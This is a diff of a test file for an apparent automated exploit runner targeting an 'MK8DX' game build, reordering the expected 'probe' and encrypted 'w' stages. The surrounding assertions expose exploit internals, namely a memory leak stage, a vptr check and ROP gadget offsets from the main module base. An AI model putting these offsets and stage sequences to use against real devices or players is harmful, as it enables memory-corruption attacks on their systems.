@@ -198,7 +198,7 @@ function replyProbe(): ProbeResult {
   };
 }
 
-test("auto ordering: K_pia -> piaTickMs -> probe -> encrypted W -> ChainA -> clean-return display rounds", async () => {
+test("auto ordering: K_pia -> piaTickMs -> encrypted W -> probe -> ChainA -> clean-return display rounds", async () => {
   const events: string[] = [];
   const socketA = new FakeSocket();
   const socketB = new FakeSocket();
@@ -245,8 +245,8 @@ test("auto ordering: K_pia -> piaTickMs -> probe -> encrypted W -> ChainA -> cle
   assert.deepEqual(events, [
     "kpia",
     "delay:123",
-    "probe",
     "w",
+    "probe",
     "leak",
     "n1:W3:4096",
     "bindB",
@@ -300,7 +300,7 @@ test("auto v4 fail-closed: unknown/misaligned vptr aborts before any display rou
       delay: (async () => {}) as AutoDeps["delay"]
     };
     await assert.rejects(() => runExploitAuto(autoOptions(), LOGGER, deps), /unknown MK8DX build/);
-    assert.deepEqual(order, ["kpia", "probe", "w", "leak"]);
+    assert.deepEqual(order, ["kpia", "w", "probe", "leak"]);
     assert.equal(n1DisplayCalls, 0);
     assert.equal(k1Called, 0);
     assert.equal(l3Called, 0);
@@ -381,7 +381,7 @@ test("auto v3 silent fallback: Chain A 0x560 -> default clean-return display sta
   assert.equal(result.call3Gadget, MAIN_BASE + 0x1de3068n);
   assert.equal(result.popG2, MAIN_BASE + 0x10ccn);
   assert.equal(result.scratchRelative, 0x129b000n);
-  assert.deepEqual(order, ["kpia", "probe", "w", "leak", "bindB"]);
+  assert.deepEqual(order, ["kpia", "w", "probe", "leak", "bindB"]);
   assert.deepEqual(bindCalls, [{ address: "127.0.0.1", port: 45124, label: "source B" }]);
   assert.equal(k1, 0);
   assert.equal(l3, 0);
@@ -497,7 +497,7 @@ test("auto v3 probe reply: routes to L-5 leak then V3-A/V3-B display (no Chain A
   assert.equal(result.callArg, S);
   assert.equal(result.scratch, S);
 
-  assert.deepEqual(order, ["kpia", "probe", "w", "l5"]);
+  assert.deepEqual(order, ["kpia", "w", "probe", "l5"]);
   assert.deepEqual(bindCalls, [
     { address: "127.0.0.1", port: 45123, label: "source A" },
     { address: "127.0.0.1", port: 45124, label: "source B" }
@@ -735,8 +735,8 @@ test("auto v4 default clean-return display sends rounds (N-1+L-3 per round, K-1 
 
     assert.deepEqual(order, [
       "kpia",
-      "probe",
       "w",
+      "probe",
       "leak",
       "n1:W3:4096",
       "bindB",
